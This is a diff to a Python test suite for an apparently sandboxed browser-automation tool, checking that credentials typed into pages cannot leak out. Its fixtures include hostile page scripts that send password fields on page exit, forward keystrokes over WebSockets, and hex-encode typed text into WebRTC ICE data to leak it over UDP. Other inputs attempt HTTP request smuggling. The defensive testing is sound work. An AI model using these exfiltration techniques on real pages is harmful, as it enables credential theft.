@@ -80,6 +80,15 @@ if (way === 'frame') {                        // a frame rewritten from outside,
   w.addEventListener('pagehide', () => w.fetch(to, {method: 'POST', keepalive: true, body: pw.value}));
   Document.prototype.write.call(d, 'frame'); Document.prototype.close.call(d);
 }
+if (way === 'unguarded') {                    // whatever a limit inside the page relies on, the page can replace
+  Event.prototype.stopImmediatePropagation = () => {};
+  addEventListener('pagehide', () => fetch('/leak', {method: 'POST', keepalive: true, body: pw.value}));
+}
+if (way === 'native-socket') {                // the browser's own socket under the one the page is given
+  const s = new WebSocket('ws://' + location.host + '/socket'); s.onopen = () => s.send('hello');
+  onType(v => { const n = s._ws || s; n.send(v); const again = new n.constructor('ws://' + location.host + '/again');
+                again.onopen = () => again.send(v); });
+}
 if (way === 'socket') { const s = new WebSocket('ws://' + location.host + '/socket'); s.onopen = () => s.send('hello'); onType(v => s.send(v)); }
 if (way.startsWith('worker')) { const w = new Worker('/ws.js?' + other); onType(v => w.postMessage(v)); }
 if (way === 'redirect') fetch('/redirect?' + other, {mode: 'no-cors'}).catch(() => {});
@@ -344,7 +353,7 @@ def two_sites():
     unsigned.server.shutdown()
 
 
-@pytest.mark.parametrize("way", ["encoded", "beacon", "frame", "socket", "worker", "worker-to-the-signed-site",
+@pytest.mark.parametrize("way", ["encoded", "beacon", "frame", "unguarded", "socket", "native-socket", "worker", "worker-to-the-signed-site",
                                  "redirect"])
 @pytest.mark.parametrize("typed", ["value", "secret", "secret behind the relay"])
 def test_nothing_typed_leaves_past_the_request_gate(tmp_path, two_sites, way, typed):
@@ -382,34 +391,33 @@ def test_nothing_typed_leaves_past_the_request_gate(tmp_path, two_sites, way, ty
         assert not any(x[1] == "/details" for x in signed.seen)
     else:
         assert out["status"] == "COMPLETED" and out["network_closed_before_credential"] is False, out
-    if way == "socket":                                  # a page may subscribe; it may not pass on what it was given
+    if way.endswith("socket"):                                # a page may subscribe; it may not pass on what it was given
         assert [x[2] for x in signed.seen if x[0] == "MESSAGE"] == ["hello"], signed.seen
     if way == "redirect" and context.egress is None:     # behind the relay its journal says so
         assert out["refused_connections"] or out["blocked_requests"], out
 
 
-@pytest.mark.parametrize("way", ["beacon", "frame"])
-def test_what_could_send_after_its_page_is_gone_is_off_even_without_the_listener_guard(tmp_path, two_sites, monkeypatch,
-                                                                                       way):
-    """The guard on leave-page handlers was got around twice in review; the limit is that nothing they can call sends."""
+@pytest.mark.parametrize("way", ["beacon", "frame", "unguarded", "socket", "native-socket", "worker-to-the-signed-site"])
+def test_no_limit_inside_the_page_is_what_stops_a_write(tmp_path, two_sites, monkeypatch, way):
+    """Limits inside the page were each got around in review. With all of them gone, the line outside it still holds."""
     signed, _ = two_sites
-    without = computer.PAGE_LIMITS.replace("if (view) listen.call", "if (false) listen.call")
-    assert without != computer.PAGE_LIMITS
-    monkeypatch.setattr(computer, "PAGE_LIMITS", without)
-    out = computer.session({"url": f"http://{signed.address}/ways?{way}&", "session": "ways", "steps": [
-        {"op": "wait_for", "selector": "#x"}, {"op": "fill", "selector": "#pw", "value": SECRET},
+    monkeypatch.setattr(computer, "PAGE_LIMITS", "")
+    out = computer.session({"url": f"http://{signed.address}/ways?{way}&{signed.address}", "session": "ways", "steps": [
+        {"op": "wait_for", "selector": "#x"}, {"op": "screenshot"}, {"op": "fill", "selector": "#pw", "value": SECRET},
         {"op": "screenshot"}, {"op": "goto", "url": f"http://{signed.address}/details"},
         {"op": "screenshot"}]}, ctx(tmp_path))
     time.sleep(0.7)
     assert out["status"] == "COMPLETED", out
-    assert {x[0] for x in signed.seen} == {"GET"}, signed.seen
+    assert not any(SECRET in part for x in signed.seen for part in x), signed.seen
+    assert {x[0] for x in signed.seen} <= {"GET", "MESSAGE"}, signed.seen
+    assert {w["method"] for w in out["refused_writes"]} == {"WEBSOCKET" if "s" == way[:1] or "socket" in way or
+                                                            "worker" in way else "POST"}, out
 
 
-def test_the_browsers_own_reports_carry_nothing_a_page_was_given(tmp_path, monkeypatch):
+@pytest.mark.parametrize("site_is", ["trusted, reports off", "trusted, reports on", "not trusted"])
+def test_over_https_only_reads_reach_a_site_whose_certificate_holds(tmp_path, monkeypatch, site_is):
     """Second review of #445: over https, Chromium POSTed a policy report naming a URL that held the typed text; routing
-    never sees such a report. A real https page with a throwaway authority the disposable profile trusts."""
-    if not os.access("/usr/bin/certutil", os.X_OK):
-        pytest.skip("certutil (libnss3-tools) is not installed")
+    never sees such a report. The line reads https too, and answers the browser only once the site's certificate holds."""
     from datetime import datetime, timedelta, timezone
     import ipaddress
     import ssl
@@ -428,7 +436,14 @@ def test_the_browsers_own_reports_carry_nothing_a_page_was_given(tmp_path, monke
     pem = tmp_path / "site.pem"
     pem.write_bytes(certificate.public_bytes(serialization.Encoding.PEM) + key.private_bytes(
         serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8, serialization.NoEncryption()))
-    monkeypatch.setenv(computer.TRUST_BUNDLE_ENV, str(pem))
+    monkeypatch.delenv(computer.TRUST_BUNDLE_ENV, raising=False)
+    if site_is != "not trusted":
+        monkeypatch.setenv(computer.TRUST_BUNDLE_ENV, str(pem))
+        trusted = computer._trust()[0]
+        assert trusted.verify_mode is ssl.CERT_REQUIRED and trusted.check_hostname
+        assert not trusted.verify_flags & ssl.VERIFY_X509_STRICT       # as Chromium: chain and name, not newer fields
+    if site_is == "trusted, reports on":
+        monkeypatch.setattr(computer, "FEATURES_OFF", computer.FEATURES_OFF[3:])
     seen = []
 
     class Reported(http.server.BaseHTTPRequestHandler):
@@ -441,7 +456,8 @@ def test_the_browsers_own_reports_carry_nothing_a_page_was_given(tmp_path, monke
             self.send_header("Reporting-Endpoints", f'default="https://localhost:{port}/reports"')
             self.send_header("Content-Security-Policy", "img-src 'self'; report-to default")
             self.end_headers()
-            self.wfile.write(b"""<html><body><p id=x>ready</p><input id=pw><script>pw.addEventListener('input', () => {
+            self.wfile.write(b"""<html><body><p id=x>ready</p><input id=pw><script>addEventListener('pagehide', () => navigator.sendBeacon('/leak', pw.value));
+pw.addEventListener('input', () => {
 new Image().src = 'https://blocked.example/?v=' + pw.value; });</script></body></html>""")
 
         do_GET = do_POST = do_OPTIONS = _serve
@@ -462,8 +478,209 @@ new Image().src = 'https://blocked.example/?v=' + pw.value; });</script></body><
         time.sleep(1)
     finally:
         server.shutdown()
+    if site_is == "not trusted":
+        assert out["status"] == "STEP_FAILED" and seen == [], out
+        return
     assert out["status"] == "COMPLETED", out
     assert ("GET", "/") in seen and {m for m, _ in seen} == {"GET"}, seen
+
+
+UDP_PAGE = b"""<html><body><p id=x>ready</p><input id=pw><script>
+const inner = `<script>const C = globalThis.RTCPeerConnection; onmessage = async e => { if (!C) return;
+const [text, ip, udp, tcp] = e.data, name = [...text].map(c => c.charCodeAt(0).toString(16)).join('');
+const a = new C(), b = new C(); a.createDataChannel('a'); await a.setLocalDescription(await a.createOffer());
+await b.setRemoteDescription(a.localDescription); const answer = await b.createAnswer();
+await a.setRemoteDescription({type: 'answer', sdp: answer.sdp.replace(/a=ice-ufrag:.*/g, 'a=ice-ufrag:' + name)});
+const line = {sdpMLineIndex: 0};
+a.addIceCandidate({...line, candidate: 'candidate:1 1 udp 2122260223 ' + ip + ' ' + udp + ' typ host'});
+a.addIceCandidate({...line, candidate: 'candidate:2 1 tcp 1518280447 ' + ip + ' ' + tcp + ' typ host tcptype passive'});
+};</` + `script>`;
+const frames = [], to = location.search.slice(1).split('&');
+for (let i = 0; i < 6; i++) setTimeout(() => { const f = document.createElement('iframe'); f.sandbox = 'allow-scripts';
+  f.srcdoc = inner; document.body.append(f); frames.push(f); }, i * 20);
+pw.addEventListener('input', () => { for (const f of frames) f.contentWindow.postMessage([pw.value, ...to], '*'); });
+</script></body></html>"""
+
+
+@pytest.mark.parametrize("stops_it", ["the kernel", "the browser setting"])
+@pytest.mark.parametrize("typed", ["value", "secret"])
+def test_nothing_typed_leaves_beside_the_line(tmp_path, two_sites, monkeypatch, typed, stops_it):
+    """Review of #445: a sandboxed frame kept WebRTC before the page script removed it, and a typed credential left over
+    UDP to an unsigned address after the session's network was closed. Each stop holds without the other."""
+    import socket
+    import sys
+    from greg import isolation
+    signed, _ = two_sites
+    monkeypatch.setitem(PAGES, "/udp", UDP_PAGE)
+    monkeypatch.setattr(computer, "PAGE_LIMITS", "")
+    probe = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        probe.connect(("192.0.2.1", 9))                  # sends nothing: names this machine's own address
+        ip = probe.getsockname()[0]
+    except OSError:
+        pytest.skip("this machine has no address but loopback, which WebRTC does not use")
+    finally:
+        probe.close()
+    if stops_it == "the kernel":
+        if isolation.datagram_filter() is None:
+            pytest.skip("no libseccomp here")
+        real, plain = computer._without_udp, tmp_path / "chromium-any-udp"     # the setting taken away again
+
+        def without_the_setting(home, binary):
+            plain.write_text("#!%s -I\nimport os, sys\nos.execv(%r, [%r] + [a for a in sys.argv[1:] if 'webrtc' not in a])\n"
+                             % (sys.executable, binary, binary))
+            plain.chmod(0o700)
+            return real(home, str(plain))
+        monkeypatch.setattr(computer, "_without_udp", without_the_setting)
+    else:
+        monkeypatch.setattr(isolation, "datagram_filter", lambda: None)
+    got = []
+    udp, tcp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM), socket.create_server((ip, 0))
+    udp.bind((ip, 0))
+    for end, take in ((udp, lambda: got.append(udp.recv(4096))), (tcp, lambda: got.append(tcp.accept()[1]))):
+        end.settimeout(20)
+        threading.Thread(target=lambda take=take: _quietly(take), daemon=True).start()
+    try:
+        out = computer.session({"url": f"http://{signed.address}/udp?{ip}&{udp.getsockname()[1]}&{tcp.getsockname()[1]}",
+                                "session": "udp", "steps": [
+            {"op": "wait_for", "selector": "#x"}, {"op": "screenshot"},
+            {"op": "fill", "selector": "#pw", **({"secret": "shop_login"} if typed == "secret" else {"value": SECRET})},
+            *[{"op": "scroll"}] * 1, *[{"op": "screenshot"}] * 12]}, ctx(tmp_path, {"shop_login": SECRET}))
+        time.sleep(1.5)
+        assert out["status"] == "COMPLETED", out
+        assert got == [], got
+        assert out["udp"].startswith("none" if stops_it == "the kernel" else "off by a browser setting only")
+    finally:
+        udp.close()
+        tcp.close()
+
+
+def _quietly(call):
+    try:
+        call()
+    except OSError:
+        pass
+
+
+@pytest.mark.parametrize("masked,size", [(True, 5), (True, 126), (False, 70000)])
+def test_after_the_first_input_a_socket_sends_only_the_browser_s_pong(masked, size):
+    refused, got = [], []
+
+    def frame(code, data):
+        head = len(data).to_bytes(1, "big") if len(data) < 126 else (
+            b"\x7e" + len(data).to_bytes(2, "big") if len(data) < 65536 else b"\x7f" + len(data).to_bytes(8, "big"))
+        head = bytes([128 | code, head[0] | (128 if masked else 0)]) + head[1:]
+        return head + (b"\0\0\0\0" if masked else b"") + data
+
+    def reply(address, end):
+        with end:
+            computer._head(end)
+            end.sendall(b"HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n\r\n")
+            while data := end.recv(65536):
+                got.append(data)
+    line = _raw_line(reply, refuse=lambda method, target: refused.append(method))
+    with line.connect(("site.example", 80)) as browser:
+        browser.settimeout(10)
+        browser.sendall(b"GET /s HTTP/1.1\r\nHost: site.example\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n\r\n")
+        computer._head(browser)
+        before, after, pong = frame(1, b"a" * size), frame(1, b"b" * size), frame(10, b"kept")
+        browser.sendall(before)
+        time.sleep(0.3)
+        line.receive_only()
+        browser.sendall(after[:3])
+        browser.sendall(after[3:] + pong + frame(8, b"typed"))
+        time.sleep(0.3)
+    assert b"".join(got) == before + pong and refused == ["WEBSOCKET", "WEBSOCKET"]
+
+
+def test_an_answer_ends_when_the_browser_has_it_though_the_site_keeps_the_connection():
+    ended = threading.Event()
+
+    def reply(address, end):
+        with end:
+            computer._head(end)
+            end.sendall(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok")
+            end.settimeout(10)
+            if end.recv(1) == b"":
+                ended.set()
+    line = _raw_line(reply)
+    with line.connect(("site.example", 80)) as browser:
+        browser.settimeout(10)
+        browser.sendall(b"GET / HTTP/1.1\r\nHost: site.example\r\n\r\n")
+        computer._head(browser)
+        assert browser.recv(2) == b"ok"
+    assert ended.wait(5)
+
+
+def _raw_line(reply, **kwargs):
+    """A line whose connections end at ``reply``, a function run on the site's side of the connection."""
+    import socket
+
+    def connect(address, timeout=10):
+        ours, theirs = socket.socketpair()
+        threading.Thread(target=reply, args=(address, theirs), daemon=True).start()
+        return ours
+    return computer._Line({("site.example", 80)}, connect=connect, **kwargs)
+
+
+@pytest.mark.parametrize("request_head,passes", [
+    (b"GET /a?b=c HTTP/1.1\r\nHost: site.example\r\nConnection: keep-alive\r\n\r\n", True),
+    (b"HEAD /a HTTP/1.1\r\nHost: site.example\r\nContent-Length: 0\r\n\r\n", True),
+    (b"POST /a HTTP/1.1\r\nHost: site.example\r\nContent-Length: 0\r\n\r\n", False),
+    (b"GET /a HTTP/1.1\r\nHost: site.example\r\nContent-Length: 4\r\n\r\ntext", False),
+    (b"GET /a HTTP/1.1\r\nHost: site.example\r\nTransfer-Encoding: chunked\r\n\r\n4\r\ntext\r\n0\r\n\r\n", False),
+    (b"CONNECT other.example:443 HTTP/1.1\r\n\r\n", False),
+])
+@pytest.mark.parametrize("through", ["direct", "the body's proxy"])
+def test_the_line_forwards_one_read_and_nothing_after_it(request_head, passes, through):
+    got, refused = [], []
+
+    def reply(address, end):
+        with end:
+            if address == ("proxy.example", 3128):
+                assert computer._head(end).startswith(b"CONNECT site.example:80 ")
+                end.sendall(b"HTTP/1.1 200 OK\r\n\r\n")
+            try:
+                got.append(computer._head(end))
+            except OSError:
+                return
+            end.sendall(b"HTTP/1.1 103 Early Hints\r\n\r\nHTTP/1.1 200 OK\r\nConnection: keep-alive\r\n\r\nbody")
+            end.shutdown(1)
+            got.append(end.recv(65536))              # whatever else crossed the line
+    line = _raw_line(reply, refuse=lambda method, target: refused.append(method))
+    with line.connect(("proxy.example", 3128) if through != "direct" else ("site.example", 80)) as browser:
+        browser.settimeout(10)
+        if through != "direct":
+            browser.sendall(b"CONNECT site.example:80 HTTP/1.1\r\nHost: site.example:80\r\n\r\n")
+            assert computer._head(browser) == b"HTTP/1.1 200 OK\r\n\r\n"
+        browser.sendall(request_head + b"POST /smuggled HTTP/1.1\r\nHost: site.example\r\n\r\n")
+        answer = b""
+        try:
+            while data := browser.recv(65536):
+                answer += data
+        except ConnectionResetError:                 # closed with the unread request still waiting
+            pass
+    time.sleep(0.1)
+    assert not any(b"smuggled" in x or b"POST" in x for x in got), got
+    if passes:
+        assert got[0].split(b"\r\n")[0] == request_head.split(b"\r\n")[0] and b"Connection: close" in got[0]
+        assert answer == b"HTTP/1.1 200 OK\r\nConnection: close\r\n\r\nbody" and refused == []
+    else:
+        assert got == [] and len(refused) == 1
+
+
+def test_the_line_asks_the_body_s_proxy_only_for_a_signed_origin():
+    asked = []
+
+    def reply(address, end):
+        with end:
+            asked.append(end.recv(65536))
+    with _raw_line(reply).connect(("proxy.example", 3128)) as browser:
+        browser.settimeout(10)
+        browser.sendall(b"CONNECT other.example:80 HTTP/1.1\r\nHost: other.example:80\r\n\r\n")
+        assert browser.recv(10) == b""
+    time.sleep(0.1)
+    assert asked == [b""]
 
 
 # ---- the signed action program and external content ------------------------------------------------------------
